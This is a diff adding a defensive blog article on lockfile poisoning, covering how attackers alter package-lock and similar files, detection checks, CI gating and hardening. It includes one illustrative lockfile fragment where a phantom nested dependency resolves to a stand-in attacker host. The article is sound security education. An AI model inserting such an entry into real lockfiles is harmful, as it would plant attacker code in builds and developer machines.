@@ -1,0 +1,179 @@
+import { Callout } from '@/components/Callout';
+
+## The file everyone trusts and nobody reads
+
+Every modern software project has a file that quietly decides what code actually runs. The manifest — `package.json`, `Gemfile`, `pyproject.toml`, `Cargo.toml`, `go.mod` — declares dependencies in human terms: names and version ranges. The lockfile — `package-lock.json`, `yarn.lock`, `Gemfile.lock`, `poetry.lock`, `Cargo.lock`, `composer.lock` — records the exact resolution of those ranges: precise versions, download URLs, and cryptographic hashes of every package in the tree, including the hundreds of transitive dependencies nobody chose directly. Builds install from the lockfile, CI caches key off it, and reviewers approve pull requests that change it by thousands of lines with a glance, because reviewing a lockfile diff by eye is practically impossible. That combination — total authority over what gets installed, near-zero human scrutiny — is exactly what makes the lockfile an attack surface.
+
+Lockfile poisoning is the family of attacks that exploit that trust. In its classic form, an attacker modifies a lockfile so that a dependency resolves to attacker-controlled code while appearing, at a glance, to be the legitimate package: the version number stays plausible, the name stays familiar, but the resolved URL points somewhere else, or the integrity hash corresponds to a malicious tarball, or an extra dependency entry smuggles in a package that was never declared. Because installers faithfully reproduce whatever the lockfile says — that is their job — the poisoned resolution flows into developer machines and CI pipelines, where install scripts and build steps execute it with the full privileges of the build environment. The attack does not need to compromise a registry, steal a maintainer's account, or find a vulnerability in any package. It only needs to change one file that everyone assumes is machine-generated and therefore safe.
+
+This article explains how lockfile poisoning works in depth: what lockfiles actually contain and why installers trust them, the main poisoning techniques across ecosystems, how the attack differs from typosquatting and dependency confusion, why code review and CI so often fail to catch it, what detection looks like in practice, and the layered defenses — frozen installs, integrity verification, registry discipline, diff tooling, and provenance — that make poisoning hard to land and easy to spot. The theme running through all of it is simple: a lockfile is code, in every way that matters, and it deserves the same scrutiny as code.
+
+![Editorial illustration of a dependency lockfile with a padlock, one malicious red package node infiltrating a glowing network graph of software packages and hash fingerprints](/images/how-lockfile-poisoning-attacks-work.jpg)
+
+## What a lockfile actually pins
+
+To see where poisoning inserts itself, look at what a lockfile entry contains. In npm's `package-lock.json`, each package entry records the resolved version, the `resolved` URL the tarball is fetched from, and an `integrity` hash — typically a SHA-512 of the tarball — that the installer verifies after download. Yarn's lockfile records version, resolved URL, and integrity similarly. Ruby's `Gemfile.lock` records exact gem versions and their dependency graph, with checksums in newer formats. Poetry and Pipenv lockfiles record versions and hashes for every artifact. Cargo's lockfile records versions, source registry, and checksums. Composer's lockfile records versions, source and dist URLs, and reference hashes. The details vary, but the structure is constant: name, exact version, where to fetch it, and usually a hash of what should arrive.
+
+That structure is a security feature before it is a vulnerability. Pinning exact versions prevents the silent drift where a build that worked yesterday pulls a new, broken, or compromised release today. Integrity hashes mean that even if a registry or mirror serves different bytes than expected, the installer detects the mismatch and fails. Reproducibility — the same lockfile producing the same dependency tree on every machine — is the foundation of trustworthy builds, and it is why the standard advice is to commit lockfiles, install from them in CI with frozen or clean-install modes, and treat unexpected lockfile changes as significant.
+
+Poisoning turns each of those strengths sideways. Exact pinning means the attacker's chosen artifact is installed deterministically everywhere. The integrity hash, which should catch tampering, instead blesses the malicious tarball, because the attacker updates the hash to match their payload — the installer verifies that what arrived matches what the lockfile said, and the lockfile is the thing that was poisoned. Reproducibility means the compromise reproduces faithfully across every developer laptop and CI runner. The lockfile is doing precisely what it was designed to do; the attacker has simply become the author of its contents. Every defense in this article follows from that observation: you cannot ask the lockfile to vouch for itself, so verification has to come from outside it — from the manifest, from the registry's own metadata, from signatures and provenance, and from human or automated review of what changed.
+
+<Callout title="The one-sentence version" tone="green">
+Lockfile poisoning modifies the file that pins exact dependency versions, URLs, and hashes so installers faithfully fetch and verify attacker-controlled code as if it were legitimate — exploiting the fact that lockfiles have total authority over builds and almost no human review.
+</Callout>
+
+## How the attack is delivered
+
+Poisoning needs a path to modify the lockfile, and there are several, ranging from social to purely technical. The most discussed is the malicious pull request. Open-source projects routinely accept contributions from strangers, and a pull request that adds a small feature alongside a large lockfile change looks ordinary — lockfiles change in bulk all the time. Buried in a diff of thousands of lines, one altered `resolved` URL or one extra dependency entry is effectively invisible, especially since GitHub and similar platforms collapse or truncate huge diffs. If the change merges, every subsequent install is poisoned, and the malicious code arrives with the project's own blessing.
+
+A second path is the compromised or careless dependency update. Automated update bots open pull requests that bump versions and rewrite lockfiles; a poisoned entry can ride along if the bot's configuration, a compromised maintainer account, or a malicious package's install script modifies the lockfile during an update. Install scripts deserve special attention here: many ecosystems run arbitrary code during installation — npm `postinstall` scripts being the famous example — and a package that runs during `npm install` can rewrite the project's lockfile on disk, so the next commit includes poison the developer never typed. The developer sees a routine lockfile change after installing something and commits it without a second thought.
+
+A third path is direct repository compromise or insider action: stolen credentials, a compromised CI token with write access, or a disgruntled contributor with commit rights. In that case the lockfile is simply one of the files the attacker can edit, chosen precisely because it attracts less attention than source code and because its effects execute at install time, before anyone runs the application. A fourth, subtler path involves merge conflicts and generated-file handling. Lockfiles conflict constantly in active repositories, and the standard resolution — regenerate, or accept one side — trains developers to resolve lockfile conflicts mechanically without reading them. An attacker who can influence one side of such a conflict, or who times a change to land amid heavy lockfile churn, benefits from that trained inattention.
+
+Finally, there is the supply-chain-of-the-supply-chain variant: a library that vendors or templates project scaffolding, a monorepo tool that syncs lockfiles, or a base image whose lockfile is copied into downstream projects. Poison placed once in a widely copied lockfile propagates to every project that inherits it. In all variants, the delivery mechanism matters less than the invariant: the poisoned file is treated as machine output, and machine output is waved through review that human-written code would never survive.
+
+## The poisoning techniques, concretely
+
+The simplest technique is URL substitution. The lockfile entry keeps the legitimate package name and version, but the `resolved` field points to an attacker-controlled host serving a trojanized tarball with the same name and version, and the integrity hash is updated to match. At a glance the entry looks normal; the version did not even change, so version-bump review heuristics see nothing. Some installers and configurations fetch from the resolved URL without checking that its host matches the expected registry, which is what makes the substitution work. Even where the registry host is checked, an attacker who can publish to a look-alike scope or a private registry mirror may achieve the same effect through a plausible URL.
+
+A related technique is hash substitution with a registry artifact: the URL stays legitimate-looking but points to a different package's tarball, or to a version that exists on the registry but contains malicious code published under a compromised account. Here the lockfile is the delivery vehicle for a registry compromise, laundering it into projects that would never have chosen that version through their manifest ranges. The manifest might say `^1.2.0`, and the poisoned lockfile pins `1.2.9` — within range, plausible, and malicious.
+
+The third technique is the phantom dependency: adding an entry for a package that appears nowhere in the manifest, wired into the tree as a dependency of a legitimate package. Because transitive dependencies legitimately number in the hundreds, one more entry with a plausible name attracts no attention, yet installers will fetch it and run its install scripts. Phantom entries are particularly insidious because manifest-versus-lockfile checks that only verify declared dependencies are present will not flag an extra. The mirror image is dependency shadowing within the tree: adding a nested copy of a package — npm's nested `node_modules` resolution makes this natural — so that one part of the application loads the attacker's version while the top-level entry remains clean. Reviewers who check the top-level entry see exactly what they expect.
+
+Version manipulation is the fourth technique: pinning a version that is older and known-vulnerable, newer than anything the manifest range should allow, or a prerelease that bypasses normal scrutiny. Downgrade poisoning is underappreciated — rolling a security-critical library back to a version with a known vulnerability does not execute attacker code directly, but it reopens a hole the attacker knows how to use, and a downgrade buried in a large lockfile update looks like ordinary churn. Finally, there are metadata tricks: altering the recorded dependency relationships so a legitimate package is recorded as depending on the attacker's package, changing registry configuration embedded in some lockfile formats, or exploiting parser differentials where the lockfile format is ambiguous enough that review tooling and the installer read different trees from the same file. That last class — what you review is not what installs — is the most dangerous, because it defeats even diligent review.
+
+```json
+{
+  "name": "example-app",
+  "lockfileVersion": 3,
+  "packages": {
+    "node_modules/left-pad": {
+      "version": "1.3.0",
+      "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.3.0.tgz",
+      "integrity": "sha512-[LABELLED_DIGEST_PLACEHOLDER_1]"
+    },
+    "node_modules/left-pad/node_modules/helper-utils": {
+      "version": "2.0.1",
+      "resolved": "https://cdn.example-attacker.test/helper-utils-2.0.1.tgz",
+      "integrity": "sha512-[LABELLED_DIGEST_PLACEHOLDER_2]"
+    }
+  }
+}
+```
+
+In that illustrative fragment, the top-level entry is pristine while a nested phantom dependency resolves to an unfamiliar host. Nothing in the manifest declares `helper-utils`; a reviewer scanning for version changes in known packages sees none. The integrity hash will verify perfectly — against the attacker's tarball. This is the essence of the attack in miniature: every individual check the installer performs passes, because the reference data itself was rewritten.
+
+| Technique | What changes in the lockfile | Why it slips past review |
+| --- | --- | --- |
+| URL substitution | `resolved` points to attacker host; hash updated | Name and version unchanged; diff line looks routine |
+| Hash/artifact substitution | Entry pins a malicious registry artifact | Version within manifest range; URL looks legitimate |
+| Phantom dependency | Extra package entry not in the manifest | Transitive trees legitimately contain hundreds of entries |
+| Nested shadowing | Attacker copy nested under a legitimate package | Top-level entry remains clean |
+| Downgrade pinning | Security library rolled back to vulnerable version | Looks like ordinary version churn in a big diff |
+| Relationship tampering | Recorded dependency edges rewired | Graph metadata is never read by humans |
+
+## What executes, and when
+
+The payload's power comes from when it runs. In ecosystems with install scripts, poisoned code executes during installation itself — on the developer's laptop when they pull and install, and in CI when the pipeline installs dependencies before building and testing. Install-time execution typically happens with the user's full privileges locally and with CI credentials in the pipeline: cloud tokens, registry publish keys, signing keys, and access to the source tree. A malicious install script can exfiltrate environment variables, modify source files so the built artifact contains a backdoor even though the repository looks clean, tamper with tests so later checks pass, or persist itself outside the project directory. Because CI artifacts are what ship to production, poisoning the build environment is often more valuable than poisoning the application directly.
+
+Even without install scripts, poisoned code runs whenever the application imports the affected package, which for a utility library may be everywhere. The malicious version can behave identically to the legitimate one except under attacker-chosen conditions — a specific header, date, environment variable, or target hostname — making it nearly undetectable in testing. It can also be patient: the first poisoned release does nothing but establish presence, and the payload activates in a later update once the entry is trusted and unexamined. And because lockfiles pin exact artifacts, the poisoned version stays installed until someone deliberately updates that entry, which may not happen for months if the package is stable and untouched. Stability, normally a virtue, extends the attack's dwell time.
+
+The blast radius extends beyond one project. A poisoned lockfile in a widely used library's repository affects that library's contributors and CI, and if the build publishes artifacts, potentially every downstream consumer. A poisoned lockfile in an application template or internal platform scaffold affects every team that starts from it. Monorepos concentrate risk: one lockfile governs dozens of services, so one poisoned entry can reach all of them in a single install. This concentration is why lockfile integrity is increasingly treated as a release-engineering concern rather than a per-developer hygiene issue.
+
+## How poisoning differs from neighboring attacks
+
+Lockfile poisoning is often confused with typosquatting and dependency confusion, and the distinctions matter because the defenses differ. Typosquatting publishes a malicious package under a name similar to a popular one, hoping a developer mistypes it into the manifest. Dependency confusion exploits resolvers that check public registries for private package names, so an attacker publishes a public package with the same name as an internal one and a higher version, and the installer fetches the attacker's. In both attacks, the manifest or the resolver's configuration is the weak point, and the lockfile, if it records the result, is merely documenting a bad resolution that already happened.
+
+Lockfile poisoning skips the manifest entirely. The declared dependencies can be exactly right, the registry configuration perfect, the names spelled correctly — and the install is still compromised, because the resolution record was rewritten after the fact. Defenses aimed at names and registries, like private-registry scoping or name-similarity checks, do nothing against a poisoned lockfile whose entries point wherever the attacker wants. Conversely, lockfile-specific defenses — verifying that every entry's URL belongs to an expected registry, that hashes match the registry's published metadata, that the tree contains no undeclared packages — do nothing against a typosquat that a developer genuinely declared. A mature supply-chain posture needs both layers, and conflating the attacks leads to buying one layer and believing you have the other.
+
+There is also a meaningful difference from a straightforward compromised-package attack, where a maintainer's account is taken over and a malicious version is published to the registry. That attack must survive the registry's own scrutiny and will eventually be noticed and yanked; projects that never update are unaffected. Lockfile poisoning can point at artifacts that never touch the public registry at all, affects exactly the projects whose lockfile was changed, and leaves no public trace for the ecosystem to discover. It is a targeted, quiet attack, closer in spirit to tampering with a build script than to publishing malware — which is precisely why it should be reviewed like a build script.
+
+## Why review and CI miss it
+
+Human review fails for structural reasons, not carelessness. Lockfile diffs are enormous, machine-formatted, and dominated by hash strings that no human can evaluate. Platforms truncate them. Reviewers rationally focus on the human-written code in a pull request and treat the lockfile as a by-product, an attitude reinforced by the fact that legitimate lockfile changes are frequent and almost always harmless. Any review process that depends on a person noticing one altered URL among ten thousand changed lines is not a control; it is a hope.
+
+CI fails in a different way: it does exactly what it is told. A pipeline that runs a clean install from the lockfile will install the poisoned tree, run the poisoned install scripts, and then run tests — which the payload, if it is well built, will pass, because breaking tests would attract attention. Vulnerability scanners check pinned versions against known-vulnerability databases; a phantom dependency with an invented name or a trojanized tarball of a legitimate version has no CVE, so the scan is green. License scanners, outdated-dependency reports, and similar tooling all consume the lockfile as ground truth. The entire toolchain downstream of the lockfile inherits its compromise, which is why detection has to compare the lockfile against something independent.
+
+That independent reference exists: the registry's own metadata. For a legitimate entry, the registry knows the package, the version, the tarball URL, and the integrity hash, and those facts were fixed at publish time. A poisoned entry typically disagrees with the registry in at least one field — a URL on the wrong host, a hash the registry never published, a version that does not exist, a package the registry has never heard of. Automated verification that cross-checks lockfile entries against registry metadata therefore catches most poisoning techniques, and it is the single highest-value control in this space. Its limits are equally clear: it cannot help if the poisoned artifact genuinely is on the registry under a compromised account, and it must be configured with the project's legitimate registries, including private ones, or it will drown in false positives.
+
+## Detection in practice
+
+Practical detection layers several checks, each cheap, none sufficient alone. First, structural validation: every package in the lockfile should be reachable from the manifest through recorded dependency relationships, every declared dependency should be present, and no entry should exist that nothing depends on. Phantom dependencies fail this check. Second, origin validation: every resolved URL should belong to an allow-listed registry host, use HTTPS, and follow the registry's URL patterns. URL substitution fails this check. Third, metadata verification: for each entry, the version should exist on the registry and the integrity hash should match the registry's published hash for that version. Artifact substitution and invented versions fail here. Fourth, range validation: pinned versions should satisfy the manifest's declared ranges, so an out-of-range pin — a sign the lockfile was hand-edited rather than generated — is flagged.
+
+Fifth, diff-aware review tooling: instead of showing reviewers the raw lockfile diff, summarize it semantically — which packages were added, removed, upgraded, or downgraded; which entries changed URL host; which hashes changed without a version change. That last signal is especially telling: a legitimate regeneration almost never changes an integrity hash while keeping the same version, because the registry artifact for a published version is immutable. A hash change without a version change means either the registry artifact was replaced, which registries generally forbid, or someone edited the lockfile by hand. Either way it demands explanation. Tools in the lockfile-linting family implement exactly these checks, and wiring them into CI as a required gate converts lockfile review from eyeballing into verification.
+
+Behavioral signals complement the static checks. Install scripts that did not exist before, new network destinations during install, unexpected files written outside the dependency directory, and build outputs that change when the source did not are all detectable with sandboxing and egress controls in CI. Provenance and signature systems add a stronger layer: when packages carry attestations linking the artifact to a specific source repository and build workflow, a poisoned entry pointing at an unattested artifact stands out. None of these replace the registry cross-check, but together they shrink the space in which poison can hide to artifacts that are genuinely published, genuinely attested, and genuinely within the manifest's intent — at which point the attack has become a different, harder attack.
+
+```bash
+# CI gate sketch: fail the build on suspicious lockfile state.
+# 1. Install exactly what the lockfile says, or fail.
+npm ci --ignore-scripts
+
+# 2. Lint the lockfile: allowed hosts, HTTPS, no phantom entries.
+npx lockfile-lint --path package-lock.json \
+  --allowed-hosts npm \
+  --validate-https \
+  --validate-package-names
+
+# 3. Flag hash changes without version changes in this PR.
+git diff origin/main -- package-lock.json | grep -E '^[+-].*integrity' 
+
+# 4. Audit the resolved tree against known-vulnerability data.
+npm audit --audit-level=high
+```
+
+The `--ignore-scripts` flag in that sketch deserves emphasis. Disabling install scripts by default, and allow-listing the few packages that genuinely need them — native builds are the usual case — removes the install-time execution vector entirely, forcing any payload to wait until the code is actually imported, where application-level controls and testing have a chance to see it. Several ecosystems are moving toward script restrictions or explicit approval for exactly this reason. It is one of the highest-leverage settings a team can change, and it costs an afternoon of allow-listing.
+
+<Callout title="The hash that changes alone is the tell" tone="blue">
+Registry artifacts for a published version are effectively immutable, so a lockfile entry whose integrity hash changes while its version stays the same was almost certainly hand-edited. Gate CI on that signal, on non-registry hosts, and on packages nothing depends on, and most poisoning techniques fail loudly instead of installing quietly.
+</Callout>
+
+## Defense in depth: making poisoning hard to land
+
+Prevention starts with how lockfiles change. The rule that does the most work is simple: lockfiles are generated, never hand-edited, and any pull request whose lockfile change cannot be reproduced by running the package manager against the manifest should be rejected. Some teams enforce this mechanically by regenerating the lockfile in CI and failing if the result differs from what was committed — a powerful check, though it must account for platform-specific optional dependencies and registry configuration differences that legitimately make regeneration non-identical across environments. Where full regeneration checks are impractical, the semantic diff summary plus the linting gate captures most of the value.
+
+Access control is the next layer. Branch protection that requires review for lockfile changes specifically, CODEOWNERS entries that route lockfile diffs to a security-conscious team, and restrictions on who can merge dependency-update pull requests all raise the cost of landing poison through the contribution path. Automated update bots should be configured to open pull requests rather than commit directly, to group updates so diffs stay reviewable, and to never auto-merge changes that add new packages or change resolved hosts. The goal is not to slow down routine updates — it is to make the unusual changes, the ones poisoning requires, automatically conspicuous.
+
+Registry discipline closes the origin side. Configure the package manager to use exactly the intended registries, scope private packages to the private registry so public look-alikes can never resolve, and prefer registry features that mirror and vet upstream artifacts. Pinning through a private artifact repository that proxies the public registry adds a checkpoint where new artifacts can be scanned and where the set of fetchable URLs is constrained by infrastructure rather than by a file in the repo. Combined with origin validation in CI, this means a poisoned URL has to point somewhere the build cannot even reach.
+
+Build-environment hardening limits the damage if poison lands anyway. CI should run with least-privilege, short-lived credentials, no standing publish keys on pull-request builds, network egress restricted to expected destinations, and install scripts disabled or allow-listed as discussed. Reproducible builds and artifact signing let downstream consumers verify that what shipped matches what the source and lockfile describe — and, just as importantly, let investigators determine exactly which artifacts were produced from a poisoned lockfile once an incident is discovered. Incident response for poisoning is its own discipline: identify every build that consumed the bad lockfile, rotate every credential those builds could touch, rebuild from a known-clean resolution, and treat developer machines that installed the poisoned tree as potentially compromised, because install scripts ran there too.
+
+Finally, there is the cultural layer, which is real. Teams that treat lockfile changes as noise will be poisoned eventually; teams that treat the lockfile as a security-critical artifact — reviewed semantically, verified automatically, changed only by generation — make the attack expensive enough that adversaries choose easier targets. The tooling to do this exists in every major ecosystem now. What has lagged is the mental model, and updating that model is most of the work.
+
+## Frequently asked questions
+
+### Is lockfile poisoning the same as dependency confusion?
+
+No. Dependency confusion exploits resolver configuration so a public package shadows a private name during resolution; the manifest and registry setup are the weak points. Lockfile poisoning rewrites the resolution record after the fact, so the manifest can be perfectly correct and the install still compromised. The defenses are different: scoping and registry configuration stop confusion, while lockfile verification against registry metadata, origin allow-lists, and phantom-entry checks stop poisoning.
+
+### If the integrity hash verifies, how can the install be malicious?
+
+Because the hash is verified against the lockfile, and the lockfile is what was poisoned. The attacker updates the hash to match their tarball, so verification passes perfectly. Integrity hashes protect against a registry or network serving different bytes than the lockfile expects; they cannot protect against the lockfile itself being rewritten. That is why hashes must be cross-checked against the registry's published metadata, which the attacker does not control.
+
+### Does committing a lockfile make us less safe?
+
+No — the opposite. Without a committed lockfile, every install resolves fresh, and a compromised or malicious new release flows in automatically with no record of what changed. A committed lockfile makes resolution explicit, reproducible, and reviewable, which is what makes poisoning detectable at all. The risk is not committing the lockfile; it is committing it without verification. Frozen installs in CI, origin and metadata checks, and semantic diff review turn the lockfile from an attack surface into a control.
+
+### What is the single most effective check against poisoning?
+
+Cross-checking every lockfile entry against the registry's own metadata: the package and version exist, the resolved URL is on an expected registry host, and the integrity hash matches what the registry published. Most poisoning techniques — URL substitution, invented versions, phantom packages, hash tampering — disagree with the registry in at least one field. Pair that with disabling install scripts by default, and you have removed both the easiest delivery and the most dangerous execution path.
+
+### Can poisoning happen without a malicious pull request?
+
+Yes. A compromised maintainer or CI account can commit a poisoned lockfile directly. A malicious package's install script can rewrite the lockfile on a developer's machine, so the poison is committed innocently with the next change. Merge-conflict resolution, where developers regenerate or accept lockfile sides mechanically, creates cover for tampering. And a poisoned template or scaffold propagates to every project that copies it. The pull-request path is the most discussed, but it is far from the only one.
+
+### What should we do if we discover a poisoned lockfile?
+
+Treat it as a build compromise, not a bad dependency. Identify every machine and CI run that installed from the poisoned lockfile, rotate all credentials those environments could access, and rebuild and redeploy artifacts from a verified-clean resolution. Developer machines that ran install scripts from the poisoned tree should be investigated as potentially compromised endpoints. Then add the verification gates — registry cross-checks, origin allow-lists, hash-change alerts, script restrictions — that would have caught it, because the same path will be tried again.
+
+## Conclusion
+
+Lockfile poisoning works because the lockfile sits at a trust boundary nobody watches: it has complete authority over what code a build fetches and executes, yet it is reviewed as machine noise. The attack rewrites resolution — a URL here, a hash there, a phantom entry in a tree of hundreds — and every downstream check passes, because every downstream check trusts the file that was tampered with. The countermeasures follow from seeing the lockfile clearly: generate it, never hand-edit it; verify it against the registry rather than against itself; summarize its changes semantically so humans review meaning instead of hashes; disable install-time code execution unless explicitly needed; and harden CI so that even a successful poison finds few credentials and little network to abuse. None of this requires exotic tooling — it requires treating one familiar file with the seriousness its authority deserves. That shift in mindset, from lockfile as by-product to lockfile as security artifact, is the kind of practical supply-chain hygiene that Ayman AL Aziz and the MeridianParagon project aim to promote, because the builds that ship the world's software are only as trustworthy as the files that describe them.
+
+## Free tools to try
+
+- [Password Generator](https://meridianparagon.com/password-generator)
+- [SHA Hash Generator](https://meridianparagon.com/sha-hash-generator)
+- [UUID Generator](https://meridianparagon.com/uuid-generator)
+- [URL Parser](https://meridianparagon.com/url-parser)
+- [Regex Tester](https://meridianparagon.com/regex-tester)
